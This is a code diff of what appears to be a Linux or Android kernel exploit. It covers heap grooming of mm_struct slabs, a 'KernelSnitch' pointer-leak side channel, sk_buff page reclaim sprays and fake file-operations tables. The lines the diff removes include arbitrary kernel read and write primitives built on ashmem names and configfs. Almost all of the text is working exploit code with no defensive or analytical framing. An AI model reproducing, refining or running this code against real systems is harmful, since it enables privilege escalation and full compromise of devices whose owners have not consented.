-    put64(p, LEFT_OFF + 0x00, fake_parent);
-    put64(p, LEFT_OFF + 0x08, 0);
-    put64(p, LEFT_OFF + 0x10, 0);
-
-    if (payload_mode == PAGE_PAYLOAD_FOPS) {
-      put_fake_fops_table(p, FOPS_TABLE_OFF);
-    }
   }
   return 1;
 }
 
-uintptr_t prepare_kernel_page(int payload_mode) {
-  /*
-   * direct worker 会从已完成主 slide 的父进程继承上一代 mm 喷射句柄。
-   * 在开始新一代 grooming 前先于当前子进程内释放这些旧 pin，避免旧的
-   * partial slab 破坏本轮 pre[24]+child_leak[1] 的分组；fork 后的 close
-   * 不会影响仍持有其独立 fd 表的父进程。
-   */
+static uintptr_t prepare_kernel_page(int payload_mode) {
   close_reclaim_sockets();
   cleanup_page_prepare_state();
   mm_objs_per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
   prepare_ctxs();
 
   skb_buf = malloc(SKB_SEND_SIZE);
-  memset(skb_buf, 0x41, SKB_SEND_SIZE);
-
-  /*
-   * guard mm 只由 /proc/<pid>/mem fd 保活；创建者在返回 fd 前已经
-   * SIGKILL+wait，避免任何 task 在 skb reclaim 之后再 exit/mmput。
-   */
-  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-    prepare_ctx.childs[i] = -1;
-    prepare_ctx.memfds[i] = clone_memfd();
+  if (!skb_buf) {
+    pr_error("skb payload allocation failed\n");
   }
 
+  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
+    prepare_ctx.memfds[i] = clone_memfd();
+  }
   for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
-    spray_ctx.childs[i] = -1;
     spray_ctx.memfds[i] = clone_memfd();
   }
 
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
   ks = kernelsnitch_setup(
-      MM_STRUCT_SZ, MM_ORDER, cpu_count, kernelsnitch_collision_count(), 0, 0);
+      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, 0, 0);
 
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
-    pre_ctx.childs[i] = -1;
     pre_ctx.memfds[i] = clone_memfd();
   }
-  child_leak = clone_leak_child();
+  pid_t leak_child = clone_leak_child();
   for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
-    post_ctx.childs[i] = -1;
     post_ctx.memfds[i] = clone_memfd();
   }
-
-  memfd_leak = open_memfd(child_leak);
-
-  for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
-    kill_child(pre_ctx.childs[i]);
-  }
-  for (size_t i = 0; i < post_ctx.mm_cnt; i++) {
-    kill_child(post_ctx.childs[i]);
-  }
-  for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
-    kill_child(spray_ctx.childs[i]);
-  }
-  SYSCHK(waitpid(child_leak, NULL, 0));
+  int leak_memfd = open_memfd(leak_child);
+  SYSCHK(waitpid(leak_child, NULL, 0));
 
   if (!kernelsnitch_found_collisions(ks)) {
-    pr_warning("KernelSnitch collision finding failed\n");
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    close(leak_memfd);
     cleanup_page_prepare_state();
     return 0;
   }
@@ -772,12 +493,9 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   kernelsnitch_bruteforce(ks);
   uintptr_t leaked = ks->mm_struct;
   if (leaked == (uintptr_t)-1) {
-    pr_warning("KernelSnitch mm_struct leak failed\n");
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    close(leak_memfd);
     cleanup_page_prepare_state();
     return 0;
   }
@@ -785,33 +503,11 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
   uintptr_t slab_off = leaked - base;
   size_t leaked_slot = slab_off / MM_STRUCT_SZ;
-  int slot_valid = (slab_off % MM_STRUCT_SZ) == 0 &&
-                   leaked_slot < mm_objs_per_slab;
-  int slot9_gate = pselect_custom_write_enabled() &&
-                   env_flag("DIRECT_DIAGNOSTIC_SLOT9_GATE", 0);
-  int direct_slot_ok = !slot9_gate || leaked_slot == 9;
-  pr_info("prepare_kernel_page leaked_mm=%016zx base=%016zx mode=%d "
-          "slot=%zu off=%04zx valid=%d slot9_gate=%d gate_pass=%d\n",
-          leaked, base, payload_mode, leaked_slot, slab_off,
-          slot_valid, slot9_gate, direct_slot_ok);
-  if (!slot_valid || !direct_slot_ok) {
-    pr_warning("prepare_kernel_page reject leaked slot=%zu off=%04zx "
-               "valid=%d slot9_gate=%d\n",
-               leaked_slot, slab_off, slot_valid, slot9_gate);
+  if (slab_off % MM_STRUCT_SZ != 0 || leaked_slot >= mm_objs_per_slab ||
+      !prepare_skb_payload(base, payload_mode)) {
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
-    cleanup_page_prepare_state();
-    return 0;
-  }
-  if (!prepare_skb_payload(base, payload_mode)) {
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    close(leak_memfd);
     cleanup_page_prepare_state();
     return 0;
   }
@@ -819,165 +515,85 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv));
   int sndbuf = 1 << 20;
   setsockopt(reclaim_sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
-  int reclaim_flags = fcntl(reclaim_sv[0], F_GETFL, 0);
-  if (reclaim_flags >= 0) {
-    fcntl(reclaim_sv[0], F_SETFL, reclaim_flags | O_NONBLOCK);
+  int flags = fcntl(reclaim_sv[0], F_GETFL, 0);
+  if (flags >= 0) {
+    fcntl(reclaim_sv[0], F_SETFL, flags | O_NONBLOCK);
   }
-  int pcp_shaping_sv[2];
-  SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_shaping_sv));
 
-  struct iovec iov;
-  memset(&iov, 0, sizeof(iov));
-  iov.iov_base = skb_buf;
-  // buffer 仍按 64 KiB 构造，共享 iov 只发送 0x8e80 字节。
-  iov.iov_len = SKB_RECLAIM_SIZE;
-
+  int shaping_sv[2];
+  SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, shaping_sv));
+  struct iovec iov = {
+    .iov_base = skb_buf,
+    .iov_len = SKB_RECLAIM_SIZE,
+  };
   struct msghdr msg;
   memset(&msg, 0, sizeof(msg));
   msg.msg_iov = &iov;
   msg.msg_iovlen = 1;
-
-  errno = 0;
-  ssize_t shaping_sent = sendmsg(pcp_shaping_sv[0], &msg, 0);
-  int shaping_errno = errno;
-  pr_info("sk_buff shaping send ret=%zd errno=%d expected=%u\n",
-          shaping_sent, shaping_errno, (unsigned int)SKB_RECLAIM_SIZE);
-  if (shaping_sent != (ssize_t)SKB_RECLAIM_SIZE) {
-    close(pcp_shaping_sv[0]);
-    close(pcp_shaping_sv[1]);
+  if (sendmsg(shaping_sv[0], &msg, 0) != (ssize_t)SKB_RECLAIM_SIZE) {
+    close(shaping_sv[0]);
+    close(shaping_sv[1]);
     kernelsnitch_cleanup(ks);
     ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
+    close(leak_memfd);
     close_reclaim_sockets();
     cleanup_page_prepare_state();
     return 0;
   }
 
   pin_to_core(CORE);
-  sched_yield();
-  sched_yield();
-  sched_yield();
-  sched_yield();
-  for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
-    SYSCHK(close(pre_ctx.memfds[i]));
-    pre_ctx.memfds[i] = -1;
+  for (int i = 0; i < 4; i++) {
+    sched_yield();
   }
-  for (size_t i = 0; i < post_ctx.mm_cnt - 1; i++) {
-    SYSCHK(close(post_ctx.memfds[i]));
+  close_ctx_memfds(&pre_ctx);
+  for (size_t i = 0; i + 1 < post_ctx.mm_cnt; i++) {
+    close(post_ctx.memfds[i]);
     post_ctx.memfds[i] = -1;
   }
   for (size_t i = 0; i < spray_ctx.mm_cnt; i += mm_objs_per_slab) {
-    SYSCHK(close(spray_ctx.memfds[i]));
+    close(spray_ctx.memfds[i]);
     spray_ctx.memfds[i] = -1;
   }
 
-  SYSCHK(close(pcp_shaping_sv[0]));
-  SYSCHK(close(pcp_shaping_sv[1]));
-  sched_yield();
-  sched_yield();
-  sched_yield();
-  sched_yield();
-  SYSCHK(close(memfd_leak));
-  memfd_leak = -1;
-  int reclaim_sends =
-      env_int_range("PAGE_RECLAIM_SENDS", SKB_RECLAIM_SENDS, 1, 64);
+  close(shaping_sv[0]);
+  close(shaping_sv[1]);
+  for (int i = 0; i < 4; i++) {
+    sched_yield();
+  }
+  close(leak_memfd);
+
   int reclaim_ok = 1;
-  for (int i = 0; i < reclaim_sends; i++) {
-    errno = 0;
-    ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
-    int saved_errno = errno;
-    pr_info("sk_buff reclaim send %d/%d ret=%zd errno=%d\n",
-            i + 1, reclaim_sends, sent, saved_errno);
-    if (sent != (ssize_t)SKB_RECLAIM_SIZE) {
+  for (int i = 0; i < SKB_RECLAIM_SENDS; i++) {
+    if (sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT) !=
+        (ssize_t)SKB_RECLAIM_SIZE) {
       reclaim_ok = 0;
       break;
     }
   }
+
   kernelsnitch_cleanup(ks);
   ks = NULL;
-
-  for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-    SYSCHK(close(prepare_ctx.memfds[i]));
-    prepare_ctx.memfds[i] = -1;
-    kill_child(prepare_ctx.childs[i]);
-  }
-
+  close_ctx_memfds(&prepare_ctx);
   if (!reclaim_ok) {
-    pr_warning("prepare_kernel_page incomplete reclaim send; rejecting page\n");
     close_reclaim_sockets();
     cleanup_page_prepare_state();
     return 0;
   }
-
   return base;
 }
 
 uintptr_t prepare_good_kernel_page(int payload_mode) {
-  int max_attempts = KERNEL_PAGE_SETUP_ATTEMPTS;
-  if (payload_mode == PAGE_PAYLOAD_SLIDE) {
-    max_attempts = SLIDE_KERNEL_PAGE_SETUP_ATTEMPTS;
-  } else if (payload_mode == PAGE_PAYLOAD_FOPS) {
-    max_attempts = FOPS_KERNEL_PAGE_SETUP_ATTEMPTS;
-  }
+  int max_attempts = payload_mode == PAGE_PAYLOAD_SLIDE ?
+      SLIDE_KERNEL_PAGE_SETUP_ATTEMPTS : FOPS_KERNEL_PAGE_SETUP_ATTEMPTS;
   for (int attempt = 1; attempt <= max_attempts; attempt++) {
     uintptr_t base = prepare_kernel_page(payload_mode);
     if (base) {
       return base;
     }
-    pr_warning("prepare_kernel_page retry %d/%d\n", attempt,
-               max_attempts);
+    pr_warning("kernel page retry %d/%d mode=%d\n",
+               attempt, max_attempts, payload_mode);
   }
-  pr_warning("prepare_kernel_page did not find usable nonzero source pointers\n");
   return 0;
-}
-
-ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t len) {
-  unsigned char blob[128];
-  memset(blob, 0, sizeof(blob));
-  put64(blob, CFG_BIN_BUFFER_OFF - ASHMEM_NAME_PREFIX_LEN, target);
-  put32(blob, CFG_BIN_BUFFER_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, len);
-  put32(blob, CFG_CB_MAX_SIZE_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
-  errno = 0;
-  int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
-  int set_errno = errno;
-  pr_info("configfs write setup fd=%d target=%016zx len=%zu ret=%d errno=%d\n",
-          fd, target, len, set_ret, set_errno);
-  if (set_ret != 0) {
-    errno = set_errno;
-    return -1;
-  }
-
-  errno = 0;
-  ssize_t wr = pwrite(fd, data, len, 0);
-  pr_info("configfs write pwrite fd=%d target=%016zx len=%zu ret=%zd errno=%d\n",
-          fd, target, len, wr, errno);
-  return wr;
-}
-
-ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len) {
-  unsigned char blob[128];
-  memset(blob, 0, sizeof(blob));
-  off_t pos = (off_t)(ASHMEM_PREFIX_COUNT - len);
-  uintptr_t page = target - (uintptr_t)pos;
-  put64(blob, CFG_PAGE_OFF - ASHMEM_NAME_PREFIX_LEN, page);
-  put32(blob, CFG_NEEDS_READ_FILL_OFF - ASHMEM_NAME_PREFIX_LEN, 0);
-  errno = 0;
-  int set_ret = try_set_ashmem_name_blob(fd, blob, sizeof(blob));
-  int set_errno = errno;
-  pr_info("configfs read setup fd=%d target=%016zx len=%zu ret=%d errno=%d\n",
-          fd, target, len, set_ret, set_errno);
-  if (set_ret != 0) {
-    errno = set_errno;
-    return -1;
-  }
-
-  errno = 0;
-  ssize_t rd = pread(fd, data, len, pos);
-  pr_info("configfs read pread fd=%d target=%016zx len=%zu ret=%zd errno=%d\n",
-          fd, target, len, rd, errno);
-  return rd;
 }
 
 int is_kernel_ptr(uintptr_t value) {
@@ -986,21 +602,4 @@ int is_kernel_ptr(uintptr_t value) {
 
 int is_direct_ptr(uintptr_t value) {
   return value >= DIRECT_MAP_BASE && value < DIRECT_MAP_END;
-}
-
-uint64_t kernel_read64(int fd, uintptr_t target) {
-  uint64_t value = 0;
-  ssize_t n = kernel_read_data(fd, target, &value, sizeof(value));
-  if (n != (ssize_t)sizeof(value)) {
-    return 0;
-  }
-  return value;
-}
-
-ssize_t kernel_write_data(int fd, uintptr_t target, const void *data, size_t len) {
-  return configfs_write_once(fd, target, data, len);
-}
-
-ssize_t kernel_read_data(int fd, uintptr_t target, void *data, size_t len) {
-  return configfs_read_once(fd, target, data, len);
 }
